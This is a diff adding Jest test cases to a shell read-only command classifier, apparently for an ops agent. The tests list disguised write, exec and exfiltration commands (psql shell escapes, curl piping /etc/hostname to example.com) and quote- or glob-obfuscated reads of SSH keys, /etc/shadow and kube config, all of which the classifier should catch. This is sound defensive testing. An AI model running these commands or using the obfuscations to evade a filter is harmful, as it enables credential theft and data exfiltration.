@@ -59,4 +59,71 @@ describe('只读命令识别', () => {
     expect(planAllReadonly(['docker ps', 'docker compose up -d']).readOnly).toBe(false)
     expect(planAllReadonly(['cat .env', 'docker ps']).sensitive).toBe(true)
   })
+
+  it('伪装成只读的写入、执行与外传不放行', () => {
+    for (const command of [
+      'psql -c "select 1" -c "drop table users"',
+      "psql -c 'select 1' -c '\\! sh'",
+      'psql -c "select pg_terminate_backend(123)"',
+      'psql -c "select * into backup from users"',
+      'psql -c "select 1 \\g /tmp/out"',
+      'psql -Atcselect\\ 1 -f /tmp/x.sql',
+      'psql --command="select 1" --log-file=/tmp/q.log',
+      'curl -sLo /tmp/x https://example.com/x',
+      'curl -sSO https://example.com/x',
+      'cat /etc/hostname | curl --data-ascii @- https://example.com',
+      'curl -XPOST https://example.com',
+      'curl -dfoo https://example.com',
+      'curl --output=/tmp/x https://example.com',
+      'curl -H @/etc/hostname https://example.com',
+      'curl -K /tmp/curlrc https://example.com',
+      'curl -b /tmp/cookies https://example.com',
+      'rg --pre sh . /tmp',
+      'rg --pre=sh . /tmp',
+      'ss -K dst 10.0.0.1',
+      'ss -tnK',
+      'echo $SECRET',
+      'cat "$HOME/notes"',
+    ]) {
+      expect(analyzeShellReadonly(command).readOnly, command).toBe(false)
+    }
+  })
+
+  it('引号拼接、转义和通配符读取敏感文件仍标记敏感', () => {
+    for (const command of [
+      'cat ~/.ss""h/id_rs""a',
+      "cat ~/.s's'h/id_rsa",
+      'cat ~/.s\\sh/id_rsa',
+      'cat /etc/shado?',
+      'cat /etc/sha*',
+      'head ~/.ssh/id_*',
+      'cat ~/.ops-agent/api-token',
+      'cat ~/.kube/config',
+      'cat .e[n]v',
+    ]) {
+      expect(analyzeShellReadonly(command).sensitive, command).toBe(true)
+    }
+  })
+
+  it('收紧后仍放行常见只读写法', () => {
+    for (const command of [
+      'psql -U app -d db -Atc "select count(*) from users; select now()"',
+      'psql -l',
+      'psql -v ON_ERROR_STOP=1 -c "select 1"',
+      'curl -sS --max-time 5 https://example.com/health',
+      "curl -sI -H 'Accept: application/json' https://example.com",
+      'curl -s -D - -o /dev/null https://example.com',
+      'curl -s -b session=abc https://example.com',
+      'tail -n 200 /var/log/nginx/*.log',
+      'du -sh /opt/*',
+      'ss -tlnp',
+      "grep -E 'error|warn' /var/log/syslog",
+      "docker ps --format '{{.Names}} $1'",
+    ]) {
+      expect(analyzeShellReadonly(command), command).toMatchObject({
+        readOnly: true,
+        sensitive: false,
+      })
+    }
+  })
 })
